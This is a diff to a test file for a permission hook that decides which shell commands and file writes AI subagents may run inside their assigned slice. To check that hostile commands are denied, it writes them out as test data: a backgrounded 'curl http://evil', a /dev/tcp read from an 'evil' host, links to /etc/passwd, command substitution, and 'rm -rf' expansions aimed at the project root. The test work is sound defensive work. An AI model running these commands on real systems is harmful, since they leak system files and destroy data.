@@ -130,7 +130,7 @@ describe('subagent edit auto-allow (rule 6)', () => {
 
   it('a task worker bound via fanout_claim may write its owned paths only', async () => {
     const l = await taskLease();
-    expect(await bind(l, 'w1', 't1', 'shards:ml-engineer-worker')).toBeNull();
+    expect(await bind(l, 'w1', 't1', 'shards:ml-engineer-worker')).toMatchObject({ permissionDecision: 'allow' });
     const ok = await W('models/a/x.py', { agent_id: 'w1' });
     expect(allowed(ok)).toBe(true);
     expect(ok.permissionDecisionReason).toContain('t1');
@@ -138,37 +138,37 @@ describe('subagent edit auto-allow (rule 6)', () => {
     expect(allowed(await W('models/a/y.py', { agent_id: 'w2' }))).toBe(false);
   });
 
-  it('a bound task worker runs its acceptance command and in-slice shell writes, not arbitrary exec', async () => {
+  it('a bound task worker runs its acceptance command, tests, scripts and in-slice writes without a prompt', async () => {
     const l = await taskLease();
     await bind(l, 'w1', 't1', 'shards:ml-engineer-worker');
-    expect(allowed(await B('pytest models/a', { agent_id: 'w1' }))).toBe(true);
-    expect(allowed(await B('python evil.py', { agent_id: 'w1' }))).toBe(false);
-    expect(allowed(await B('mkdir -p models/a/sub', { agent_id: 'w1' }))).toBe(true);
-    expect(allowed(await B('mkdir -p models/b/sub', { agent_id: 'w1' }))).toBe(false);
-    expect(allowed(await B('ls models', { agent_id: 'w1' }))).toBe(true);
+    for (const command of ['pytest models/a', 'python train.py', 'npm test', 'mkdir -p models/a/sub', 'ls models', 'grep -rn foo models | sort | head -5',
+      "sed -i 's/a/b/' models/a/f.txt", "perl -pi -e 's/a/b/' models/a/f.txt", './run.sh']) {
+      expect(allowed(await B(command, { agent_id: 'w1' })), command).toBe(true);
+    }
+    expect(denied(await B('mkdir -p models/b/sub', { agent_id: 'w1' }))).toBe(true);
   });
 
-  it('in-slice shell writes are allowed only for plain file commands', async () => {
+  it('a bound worker is denied, never prompted, for outward actions, links and expanded write targets', async () => {
     const l = await taskLease();
     await bind(l, 'w1', 't1', 'shards:ml-engineer-worker');
     expect(allowed(await B('echo x > models/a/f.txt && ls models/a', { agent_id: 'w1' }))).toBe(true);
     for (const command of [
-      "sed -i 's/a/b/' models/a/f.txt",
-      "perl -pi -e 's/a/b/' models/a/f.txt",
       'curl -o models/a/f http://x',
       'wget -O models/a/f http://x',
+      'git push origin main',
+      'npm install left-pad',
+      'pip install requests',
+      'dbt run --target prod',
+      'docker run x',
       'ln -s /etc/passwd models/a/p',
       'echo $(whoami) > models/a/f.txt',
-      // a lone & backgrounds a second command that writesOf does not see as a write
+      // a lone & backgrounds a second command
       'touch models/a/x & curl http://evil',
       // shell expansion: writesOf checks the literal path, the shell deletes the project root
       'rm -rf models/a/{..,x}/..',
       'rm -rf models/a/$X',
       'rm models/a/[.][.]',
       'rm -rf models/a/*',
-      // a program run by path is not the plain command it is named after
-      'models/a/rm -c models/a/x',
-      './rm models/a/x',
       // links out of the slice
       'cp -s /etc/passwd models/a/p',
       'cp -l /etc/passwd models/a/p',
@@ -177,8 +177,10 @@ describe('subagent edit auto-allow (rule 6)', () => {
       'cat < /dev/tcp/evil/80 > models/a/f',
       // an unquoted heredoc expands its body
       'cat > models/a/f <<EOF\n$(id)\nEOF',
+      // not classifiable as safe
+      'jq . x.json > /tmp/out',
     ]) {
-      expect(allowed(await B(command, { agent_id: 'w1' })), command).toBe(false);
+      expect(denied(await B(command, { agent_id: 'w1' })), command).toBe(true);
     }
   });
 
@@ -210,7 +212,7 @@ describe('subagent edit auto-allow (rule 6)', () => {
   it('a Codex bound task worker apply_patch inside its slice is allowed', async () => {
     const l = await taskLease();
     const claimed = await call(`mcp__shards__fanout_claim`, { lease_id: l.id, slice_id: 't1' }, { agent_id: 'w1', agent_type: 'default' }, { SHARDS_HOST: 'codex' });
-    expect(claimed).toBeNull();
+    expect(claimed).toMatchObject({ permissionDecision: 'allow' });
     const patch = '*** Begin Patch\n*** Add File: models/a/p.py\n+x\n*** End Patch';
     const o = await call('apply_patch', { command: patch }, { agent_id: 'w1', agent_type: 'default' }, { SHARDS_HOST: 'codex' });
     expect(allowed(o)).toBe(true);
@@ -220,11 +222,27 @@ describe('subagent edit auto-allow (rule 6)', () => {
     const l = await taskLease();
     const card = require('../runtime/fanout').claimSlice(sess, l.id, 't1');
     expect(card).toMatchObject({ lease_id: l.id, slice_id: 't1', owned_paths: ['models/a'], acceptance: 'pytest models/a' });
+    expect(card.rules).toContain('task-result');
+    expect(card.rules).not.toContain('verdict');
+  });
+
+  it('a task lease card carries the acceptance cwd', async () => {
+    const l = await L.openLease(sess, {
+      owner: 'task', worker_type: 'ml-engineer', slices: [{ id: 't2', paths: ['models/a'] }],
+      meta: { acceptance: { t2: 'pytest' }, acceptance_cwd: { t2: 'models' } },
+    });
+    expect(require('../runtime/fanout').claimSlice(sess, l.id, 't2')).toMatchObject({ acceptance: 'pytest', acceptance_cwd: 'models' });
+  });
+
+  it('fanout_collect refuses a task lease and leaves it open', async () => {
+    const l = await taskLease();
+    await expect(require('../runtime/fanout').collectFanout(sess, l.id, [{ slice_id: 't1', verdict: 'APPROVED' }])).rejects.toThrow(/no active fanout, review lease/);
+    expect(L.listActive(sess).some((x) => x.id === l.id)).toBe(true);
   });
 
   it('allows a bound fan-out worker Write inside its slice, still denies outside', async () => {
     const l = await openTwoSlice();
-    expect(await bind(l, 'ag1', 's1')).toBeNull();
+    expect(await bind(l, 'ag1', 's1')).toMatchObject({ permissionDecision: 'allow' });
     expect(allowed(await W('models/a/z.py', { agent_id: 'ag1' }))).toBe(true);
     const d = await W('models/b/z.py', { agent_id: 'ag1' });
     expect(denied(d)).toBe(true);
@@ -243,5 +261,56 @@ describe('subagent edit auto-allow (rule 6)', () => {
     const o = await W('models/a/x.py', { agent_id: 'w1' });
     expect(denied(o)).toBe(true);
     expect(allowed(o)).toBe(false);
+  });
+});
+
+describe('rule 7: approved Shards subagents get allow or deny, never a host prompt', () => {
+  const { StateStore } = require('../runtime/state/store');
+  const C = { agent_id: 'c1', agent_type: 'shards:data-modeller-service' };
+  const allowed = (o) => !!o && o.permissionDecision === 'allow';
+
+  it('a consult subagent reads, runs read-only pipelines, tests and scripts, and Shards tools without a prompt', async () => {
+    expect(allowed(await call('Read', { file_path: path.join(tmp, 'x') }, C))).toBe(true);
+    expect(allowed(await call('WebFetch', { url: 'https://example.com' }, C))).toBe(true);
+    for (const command of ['git status', 'grep -rn foo models | sort | uniq -c | head', 'jq .a x.json', 'python check.py', 'pytest tests/test_x.py']) {
+      expect(allowed(await call('Bash', { command }, C)), command).toBe(true);
+    }
+    expect(allowed(await call(PFX + 'load_phase', { agent: 'x' }, C))).toBe(true);
+  });
+
+  it('a consult subagent writes only in its scratch dirs; everything else it cannot classify is denied', async () => {
+    expect(allowed(await call('Write', { file_path: path.join(tmp, '.shards/review/r1/s1/repro.py'), content: 'x' }, C))).toBe(true);
+    expect(allowed(await call('Write', { file_path: path.join(tmp, 'shards/p/.shards/branches/b1/x.md'), content: 'x' }, C))).toBe(true);
+    expect(denied(await call('Write', { file_path: path.join(tmp, 'models/x.py'), content: 'x' }, C))).toBe(true);
+    expect(denied(await call('Write', { file_path: path.join(tmp, '.shards/state/gates.json'), content: 'x' }, C))).toBe(true);
+    for (const command of ['echo x > models/x.py', 'git push', 'gh pr create', 'docker ps', 'sort -o out.txt in.txt', 'rg --pre ./x foo']) {
+      const o = await call('Bash', { command }, C);
+      expect(denied(o), command).toBe(true);
+      expect(o.permissionDecisionReason, command).toContain('shards:');
+    }
+  });
+
+  it('a lead subagent (bare agent name) writes its deliverables in the project, never Shards internals', async () => {
+    const LEAD = { agent_id: 'l1', agent_type: 'shards:data-scientist' };
+    expect(allowed(await call('Write', { file_path: path.join(tmp, 'shards/churn/project-specs.md'), content: 'x' }, LEAD))).toBe(true);
+    expect(allowed(await call('Bash', { command: 'mkdir -p shards/churn/notebooks' }, LEAD))).toBe(true);
+    expect(denied(await call('Write', { file_path: path.join(tmp, '.shards/state/gates.json'), content: 'x' }, LEAD))).toBe(true);
+    expect(denied(await call('Write', { file_path: path.join(os.homedir(), 'x.txt'), content: 'x' }, LEAD))).toBe(true);
+    expect(denied(await call('Bash', { command: 'git push' }, LEAD))).toBe(true);
+  });
+
+  it('a pending gate still denies a consult subagent running scripts (rule 3 wins)', async () => {
+    const st = new StateStore(tmp, SID);
+    await st.update('frames', () => ({ frames: [{ id: 'f1-syn', agent: 'syn', gates: ['g1'] }] }));
+    await st.update('gates', () => ({ gates: { g1: { id: 'g1', frame: 'f1-syn', agent: 'syn', status: 'pending' } } }));
+    expect(denied(await call('Bash', { command: 'python check.py' }, C))).toBe(true);
+    expect(allowed(await call('Read', { file_path: path.join(tmp, 'x') }, C))).toBe(true);
+  });
+
+  it('non-Shards subagents and non-Shards MCP tools keep the host settings; SHARDS_GATE_ENFORCE=0 turns rule 7 off', async () => {
+    expect(await call('Bash', { command: 'python check.py' }, { agent_id: 'g1', agent_type: 'general-purpose' })).toBeNull();
+    expect(await call('mcp__warehouse__query', { sql: 'select 1' }, C)).toBeNull();
+    process.env.SHARDS_GATE_ENFORCE = '0';
+    expect(await call('Bash', { command: 'docker ps' }, C)).toBeNull();
   });
 });
